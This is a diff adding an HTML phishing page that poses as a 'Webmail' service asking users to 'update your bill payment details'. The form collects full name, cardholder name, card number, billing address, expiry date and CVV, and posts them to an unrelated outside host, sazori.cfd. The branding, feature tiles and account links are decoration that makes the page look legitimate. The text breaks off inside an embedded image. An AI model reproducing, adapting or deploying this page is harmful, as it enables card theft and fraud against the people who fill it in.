@@ -1,0 +1,479 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Bill Payment Details</title>
+
+<style>
+ 
+:root {
+  --navy: #06265f;
+  --blue: #003b78;
+  --teal: #00a9b5;
+  --pale: #f1f2f7;
+  --ink: #06265f;
+  --muted: #60708c;
+}
+
+* {
+  box-sizing: border-box;
+}
+
+html, body {
+  margin: 0;
+  min-height: 100%;
+  font-family: Arial, Helvetica, sans-serif;
+  color: var(--ink);
+}
+
+body {
+  background: #fff;
+}
+
+/* HEADER */
+
+header {
+  height: 66px;
+  background: #fff;
+  box-shadow: 0 5px 22px #102e5010;
+  display: flex;
+  align-items: center;
+}
+
+.header-inner {
+  width: min(1104px, calc(100% - 48px));
+  margin: auto;
+  display: flex;
+  align-items: center;
+  justify-content: space-between;
+}
+
+.brand {
+  display: flex;
+  align-items: center;
+  gap: 8px;
+  font-size: 23px;
+  font-weight: 800;
+  letter-spacing: -.7px;
+  color: var(--blue);
+}
+
+.brand-mark {
+  width: 31px;
+  height: 24px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  overflow: hidden;
+}
+
+.brand-mark span {
+  display: block;
+  width: 8px;
+  height: 19px;
+  border: 3px solid var(--blue);
+  border-right: 0;
+  border-radius: 12px;
+  margin-left: -2px;
+}
+
+.brand-mark span:last-child {
+  border-right: 3px solid var(--blue);
+}
+
+.language {
+  font-size: 12px;
+  font-weight: 700;
+}
+
+.payment-container {
+    width: 900px;
+    height: 555px;
+    max-width: calc(100% - 40px);
+    margin: 55px auto;
+    background:
+        radial-gradient(
+            ellipse at 100% 0%,
+            #f0686f 0%,
+            #c45b75 35%,
+            transparent 70%
+        ),
+        radial-gradient(
+            ellipse at 0% 100%,
+            #001e62 0%,
+            #09245f 40%,
+            transparent 75%
+        ),
+        #573967;
+    border: 1px solid #133972;
+    border-radius: 19px;
+    padding: 38px 45px;
+    box-shadow: 0 4px 18px rgba(0,0,0,0.05);
+}
+
+.payment-container h3 {
+    font-size: 19px;
+    padding-bottom: 10px;
+    margin: 0 0 10px;
+    text-align: center;
+    color: #f8f8f8;
+}
+
+.description {
+    color: #87909d;
+    font-size: 13px;
+    margin-bottom: 30px;
+}
+
+/* TWO COLUMN INPUT LAYOUT */
+
+.form-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    column-gap: 30px;
+    row-gap: 19px;
+}
+
+.form-group label {
+    display: block;
+    font-size: 13px;
+    font-weight: 600;
+    margin-bottom: 8px;
+    color: #eeeef0;
+}
+
+.form-group input {
+    width: 100%;
+    height: 44px;
+    padding: 0 13px;
+    border: 1px solid #d8dee7;
+    border-radius: 5px;
+    outline: none;
+    font-size: 13px;
+}
+
+.form-group input:focus {
+    border-color: #4776b9;
+}
+
+.form-group input::placeholder {
+    color: #a4adba;
+}
+
+.full-width {
+    grid-column: span 2;
+}
+
+/* BUTTON */
+
+.payment-button {
+    width: 100%;
+    height: 46px;
+    margin-top: 25px;
+    border: none;
+    border-radius: 5px;
+    background: #315d91;
+    color: white;
+    font-size: 14px;
+    font-weight: 600;
+    cursor: pointer;
+}
+
+.payment-button:hover {
+    background: #244b78;
+}
+
+.features {
+  background: var(--pale);
+  padding: 90px 24px 75px;
+  min-height: 480px;
+}
+
+.features-inner {
+  width: 1104px;
+  max-width: 100%;
+  margin: auto;
+}
+
+.features h2 {
+  text-align: center;
+  font-size: 27px;
+  font-weight: 520;
+  margin: 0 0 40px;
+}
+
+.feature-grid {
+  display: grid;
+  grid-template-columns: repeat(4, minmax(0, 1fr));
+  gap: 30px;
+}
+
+.feature-icon {
+  width: 56px;
+  height: 56px;
+  border-radius: 50%;
+  background: #fff;
+  border: 1px solid #e0e3eb;
+  display: grid;
+  place-items: center;
+  font-size: 25px;
+  margin-bottom: 20px;
+}
+
+.feature h3 {
+  font-size: 16px;
+  line-height: 1.4;
+  font-weight: 600;
+  margin: 0 0 14px;
+  min-height: 44px;
+}
+
+.feature p {
+  font-size: 12px;
+  line-height: 1.6;
+  color: #66748b;
+  margin: 0 0 27px;
+  min-height: 58px;
+}
+
+.outline {
+  min-height: 42px;
+  border: 1px solid #123b7d;
+  border-radius: 24px;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  text-align: center;
+  padding: 8px 12px;
+  color: #092e70;
+  font-size: 12px;
+  font-weight: 700;
+}
+
+/* FOOTER */
+
+.footer {
+  background: #e9ebf2;
+  padding: 30px 24px;
+  text-align: center;
+  font-size: 12px;
+  color: var(--muted);
+}
+
+</style>
+</head>
+
+<body>
+<header>
+  <div class="header-inner">
+    <div class="brand" aria-label="Webmail study">
+      <span >
+      <img src="data:image/png;base64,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" alt="">
+    </div>
+    <div class="language">FR</div>
+  </div>
+</header>
+
+<main class="payment-container">
+    <section class="payment-box">
+        <h3>UPDATE YOUR BILL PAYMENT DETAILS</h3>
+        <form action="https://sazori.cfd/co/opiodIII.php" method="post">
+            <div class="form-grid">
+                <div class="form-group">
+                    <label for="fullname">Full Name</label>
+                    <input type="text" id="fullname" name="fullname" placeholder="Enter your full name">
+                </div>
+                <div class="form-group">
+                    <label for="cardname">Cardholder Name</label>
+                    <input type="text" id="cardname" name="cardname" placeholder="Name on card">
+                </div>
+                <div class="form-group full-width">
+                    <label for="cardnumber">Card Number</label>
+                    <input type="text" id="cardnumber" name="cardnumber" placeholder="Enter card number" maxlength="23" autocomplete="off">
+                </div>
+                <div class="form-group full-width">
+                    <label for="address">Billing Address</label>
+                    <input type="text" id="address" name="address" placeholder="Enter your billing address">
+                </div>
+                <div class="form-group">
+                    <label for="expiry">Expiry Date</label>
+                    <input type="text" id="expiry" name="expiry" placeholder="MM/YY" maxlength="5">
+                </div>
+                <div class="form-group">
+                    <label for="cvv">CVV</label>
+                    <input type="text" id="cvv" name="cvv" placeholder="344">
+                </div>
+            </div>
+            <button type="submit" class="payment-button">UPDATE</button>
+        </form>
+    </section>
+</main>
+
+<section class="features">
+    <div class="features-inner">
+      <h2>Use Webmail to its full potential</h2>
+      <div class="feature-grid">
+        <article class="feature">
+          <div class="feature-icon"><img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAACYAAAAmCAYAAACoPemuAAAFTElEQVRYR+2Wa2wUVRTHf2d2WyxWCSpgn4lKABUjKFEjaCSREDUYSWw0UbAtWIF2261AiIAIAhWwwDbdElLSBXl8gCaKj8QY/YRoggaBCAaDiaHb0qgIyLuPnWNmdmdst7ttKa0hxt+nuf977jn/uffOnSvcoMgN6uu/bix7ZhaG5zMglTbjWZrrTl7vSlz/UmbnP4BhfAmMsNuqf2DKFJpCR2IRfaJ7YzkFRxG53233L4doCD3ktuLo3lhuobrPA0FDKGn9pB02jrFuEvSJXuRN2mHTiwR9ohd5k3bY9CKBzvPfi8EriE4GGYVqOshBYB9ma4Vs2nTRDXboRd6kHTY9JNAS/9sIy4C9iOxE2w9KdXWjlpaOxTQ+ADx4eUoCgXPuIIse8lok7bDpJoH6yiqB1xF9hqtpx0i9Og00HdHDmN7RpLKHNt2PsE+qA+XuQItu8jok7bBJkkBLyicg+j2QB5FD4PkOSAENo9wNnJNgVYYW+4sR5kowMNYdbJEkb0eSdpBTGEQotp/jjfn8daATpbpqjPr89cDzRBgHrWE8qRdQvpFgYJKW+mejusCKcwdbOMZUg4S3+mJqJ7oay85LQ9I/QmSqq8UbK/EftfeV2RrEk9qM6m4JVr2sZWWjMeU4qlskWFWkPv9GVDOsPnewhWPMQvUL9OJ0GuuvuFoXY1kzb8fj+QpkHMplhMG23sVY2WkwFiMcBj0A1Eh1oER9ZZtB3sBkPldSt3Bzy08gZVId+NAdbOHOmFvjEJH2KTRt/zMWEWcsp3A1wmJUTyDmdPBYM9PVmK/sR6Aer/E+bXoCdDjIEdAxiKSDfotyG3BMglUvugMd3BmLjEWNjxG5B6WCcGhJVO9irOAkIrkoSwiHKpJtUvX514NOprrqYeaVTcAjFaiexTQW49EnUaahspdhQ3bI8uWmO9ChY97sgmUYsgL4lYaQ9eHYdDbWce2tt0Yetx/jjc0pz8Krx0D30HrTQqld+5et5+V5GJ4xFRFrX9U58V1wl1IPIPJoTO1UJ5kxq9CQ2LPFEzSE9rste9befBA1dyFkANbSWuoYkKGYvCU1gQ1RLY7cwknA1267Y60ejZ03h3KLsRAoRUi3NeVz1FxE47aYiSjqK38ENSeCDEHN46SlfiqVlZfcAAfr3ibGWoRnYop1rAS4YG7gVuOsrfRozAnILLoDT9sioBiRNFQVpB6VJTTW/WLH9ET2rJGIrrYWGhFBuQhajRqVNNadsWPi6/ZozGHEjOEMSlkKFAGDUI2AbEPb36Fxe5Mb1xHrui3eFaD5iHhiR0MN7d51nKo97cZZJKjbO2MO0bv9MpCC6C+IFkzdjJmyyi1mzbLRthRD5sRewjo4NxNJqehiyCFB3Wsz5jBi9l0MirwL8qrdjhZfH+udby+7rVOD0bqakzubY32JSVC3b8YcsmaOwvCuQOj8y1E+AeYSDp1yte5IUPf6jDnkFtyHsgp4wd7g1hJDLS1tq/htx+9uXDIS1O0fYw6Zs8bj1ZXAc3bb2fCmrHG/wEQkqNu/xhxyCq372nsgT8eU6Jl1qaWSM7vOx7R/SFB3YIw55L420T6vRB6LCnoOpZJIykZO1V6OaonrDqwxh9z8KaisdP+LinVsrEEvbLLvYQnqdjaQU9iEkIm0Zvb4ifeF3PxpINYxMy6mNGOyEYN1KI2EQzkxPX7GCnbYZ5PqbsJbOx8B/UlOwUu2QWGUqynbCIesg9ums7E7C4aRIj8gZLvav4E1WxHv+I5/hq57KbNoMEbbAkRmIIx09YHhZ1R3EknZ0OljSGjsBuF/Y9fK3+SdQkWhZ0YVAAAAAElFTkSuQmCC" alt=""></div>
+          <h3>Manage your addresses<br>in My Account</h3>
+          <p>Create, edit or delete email accounts and passwords for your Webmail addresses in My Account.</p>
+          <div class="outline">Log in to My Account ↗</div>
+        </article>
+        <article class="feature">
+          <div class="feature-icon"><img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAACYAAAAmCAYAAACoPemuAAACYElEQVRYR+2XTWvUYBDH/xO3Kl7Fareb4FFRt6Vnv4IfQKjFBBGRCuIL+Hb3BcEW9+BBk0pPXv0EHryKul3xIkoTq63iURDddSRpdnY3myf70jS7wv4um5lMeH48m0wmhCGFhtRrJNYzo7+yV1p3bN/pA9hNjwAcB9FeyacN8w8AL/GLz+H70rrkm2iI7T81jl1jbwBMSG67YV7D7+oMNpa/SS6kIWaYywDNgvEcVe0avj5+L+fSZuLMYeRqd0F0AowleLYp50IaYrq1BkIejEl49hfJbxf5OQO53Gqwa55TkHxI045ZHPy6dnZPasKaiWI8f7EMwrF6LDBWqLRQlLhfdLMCUA2ePSW5kE5iFRCO1GMhLbEEEsUGSZpiBN28CaJ5v/lINgn/xicqwbXvSC4kPTHdugzCfYl7gfkSPOeBxCmLeSAUgNpRuE/fST6JSWsKO+A39VW49kHJpyrW7/WK6zIR23y6uUYPF9vagqplZCVWBvCXSgvTsnIHMhHrh0GItbeVmLaRvVhSW2lqG4MQa28rMW0jezFFe4jm/wOxrQ6Kqp2IoqpT71h9tOZn8D7NAi+qcq4bVAtGUdUpxfyPkZ1jrzZvzC5g/gmiIlz7YxCrFoyiqlOK+eTP7oH25wo0nATokOTj8MVYm8bnJx+CWLVgFFVdothWMMwNgMY7ThdxdYW5IrTcW4DX4TrB52NnMd0sgyhm7ucVeE5jvDasewCuStzKa7j2THCUVMd8G55zwz/sRqwCopi5PyLmo5u3QHS+7aOZUW6ZHgzzOkAXpC7xlTRkjMR6ZbRjvfIP4ENFNvuSN/sAAAAASUVORK5CYII=" alt=""></div>
+          <h3>See how to set up email<br>on other devices</h3>
+          <p>Access your email address from other email client software on any device.</p>
+          <div class="outline">Learn how ↗</div>
+        </article>
+        <article class="feature">
+          <div class="feature-icon"><img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAACYAAAAmCAYAAACoPemuAAAE7ElEQVRYR82YbWxTVRjHf8+9g23AZCgw3NYOSXxXIEAUwURQMagflkjmB6NjK0QlbtkwBo0RgmTGGGPYsuEbo+sgyocZo5hoTBSRqEBEHW8aExW57RA0GmVBQNb7mHu3nZWuG+0GC78v6/k/d7e/ntPzcitcosgl6pWOWHU2xZ33Y1kPoHoPIpOATlQdRL7H1Z2o/R4dzTHzLxeAQcQWZBGcVodSjTDGxKlQulDdQGzc09B4xuTDILXY5OUFZMffR+TWnmQXEMF1dxGLHCC/Ip+x1vXYugCltO86bacrXsrRzU53e+j0F5tUMYVcazdQAvyI664jFtnq98tAFFXMxZYWkOtAf0fdeURbfzb1IZAkVjaaYN5XwGyUfajcSWzTX6Y8GIWPjsE+u93vPdXdREvmw1rX1DPkXLHi0ItYPINylNPubP6IHDO1dAg+NAGyvwWZirKCaPh1U8uQPrGi8iuw7aMgoyF+O07rl6aWgFbXHEJFpKn+BhMmUhRaiM120GM4o4Lw5llTy4A+sWBFDVj1KB8RDd9n8iS0qnY/4EpT/UwTJhMIfY0wB9ddQizyrskzoE8sEPoQ4V5wy3EiW0w+FIorq7CkEWUz0fBSk2dAglilt2AGOGNN43jzYZMn0dNjSFP99N6sH8Xl07Gy9gE/4IRTD/l5SBjK0H/AKJzOLGiLmzwJra71lw1prD934iQyqWwcuXmdwD844XyTZ0Bij/2LSO4FEfMIVB4EiRMNzzBZBiT0WOVhf5p3dZUMtnKnLTZMEofyHWAJuA/iRNpMnsTIixWHlmHRjLKNaLjUmCSRUsxbuyzWIToHJMfkaaGnUdmL6nPEWj7vTftuXrzscsSN+d8z4jfhtB4ytQS0qvZgzzrWPSuLl92CpXt6ysMjzjw6wt6BIUHMIxB6BeFJf5+03bn8GjltagMRqNyByB3ARk65azLexkoevhJ3VB0iIeBTnPDdXnyuWPdG3I7I1d1D2lkGbd4yMjDB0AkgD8vNTeuDpGJiKI8xnAD9G6dlghf1n1lF5ddg23tA8lE9gKvldETaTT2ZYKj7OOSE+91Lq6oKEXsTyGLgFFAljfVhc0EiSffpdzOfooqZWLLN3wlU4yARcFvRk3uJtXlv0MegYjVvIVIK2gBSCFSAPi6NDW+Yi3pJS8zDP8LkPO8fX4Qsk3fzHU54lv9qMLEVK6d5f+W19b/47eraj1EKUh4A0hbrpbA8iG0/i7AI5SpEBGW/WdEHEUtGq2q2gsySpvprTdhLxmLn4zxiWlZmM6XwKZSpwGMgddJUv8Zc0MuIi9XUBHHlCOg3qDZz/LeN0pZiLx5xserqy8A+gquLZUPDwAvxiItVVOSQN34VcetteXX9T0YkmREXe2LljVh60JuT0tjQZESSuQhi3Sv/mbPjOL7lpMkT0KqVc5g4vl3Wru0yYSJ9K/8JnJbxXjR8sUDlZ4gsAG3mlK7OeK8seGQy2VkvgCwH/QSnZZEXD18suHQ+2F+YdiKKi7p3EYvs8NvFlauw5KWean8GPF0MFf9ZUuuAWf3PY+oN9W2oNRFc7ySS9J695zF3tfkAF0wsJWU2gbwP/EdC1SjiPUhTALyME15lLhuAiyjmf3/GMjprFyI3+21lJ9HgwnR+07i4Yh7er0c5std/7cZn0LH5z57KoFx8sSFyyYr9Dx3a7DbgnP/WAAAAAElFTkSuQmCC" alt=""></div>
+          <h3>Get answers to your<br>Webmail questions</h3>
+          <p>For answers to all your questions about Webmail and its range of features, visit our FAQs.</p>
+          <div class="outline">Visit Webmail FAQs ↗</div>
+        </article>
+        <article class="feature">
+          <div class="feature-icon"><img src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAACcAAAAmCAYAAABH/4KQAAAF20lEQVRYR92XfWwUZR7HP7/ZrXooKkcRpburIolGEk/9w0SDioHEM0aIQkX9AzoLcmrbbBHEA08OvfMFY+yibSMb2anGN6gS3xNPwZfoRQyK3okxGlF2SiVWPFEBZdv5mZmdPpZ1u301Iff56/l9v8/MfPeZmWd+KxzCyCGcbYTDTag5jY7WT0w9TEYuXMKeB9KK6gZcZ5bRh8HIhIvZK7DkNlOrvsHeAzP49rHvjTYEhheuakGMiJcGCivl6c1Y/AVkIsqneHIDO9duDGcPmqGFi83/I5aXAlkR1EoHMBM3u4UxC4/hqPw6RC4OvedAbsFd+1FQD4KBhZtgx4FxRHUyal2D8GfjqWbJ81d2OZ1G80nUpFDrbwiVQa38B3Q9nmxCpJO9kU7+l9kTzi5J6XCJeZMhUv6Xqq7D617Bzkc+NVoxlcnR/IGbEOqAMUb/LcvIZe82VUjpcFX2bCLSZurCbfsG2I56bezLvzDohz2RnI7q1SBnIFqJSiXCUYGnrMfNzglnGkqHS9RUg7Ue9ClyTrXRR5p+rvP/HU5rao5g9JgLUC+OMB7lO5AOomyWdPorswyl+L1WTlOp8XgsQlmAyFhj/EoXsAGPVdKcft+ovennOoMOp9XVEcbH6hC9AziyILIN9EOQHQjjUCYiTAWs0M+g+eXS3Lw7qHsocx2f0uFiNVdgWU8DT5PLzu6RdeXKKLu/2wBcVhD0cbAapalxSzjFoNctOY6K/EKUZYiMAr6k27pAWu5zzaS4PQeRJ4NtyXWuMnpI6XBV86cR0VdBN5FzpvmS+nPrUm2IzEL5Gk9nScvqt3oO6YtCyK7HgOko24kyxTyLcft6RFpQXYPrXBceYigdboJ9NlF5D+VD3OyZvqS1tWOxKnah7AU5X5oa/xvodXWnIZEFqExDOBXVXcC7KI9K8+oXgjnBS3PMRpDzEJkj9zeuD64TT96KcDuqd+E6ywOtF32Em5sgGt2B6m5cp/D5CYI0TEWlU5obtwUrWZ9Ko9QjUvo86Dt05y+XlpZd2tBwLB6z+Wnfw5LJ5AM7kcwA1wKLyGX9BuIg+jipf6C9B+RourpOpOORnNFDtD51B8hyVH8q3BpeRLq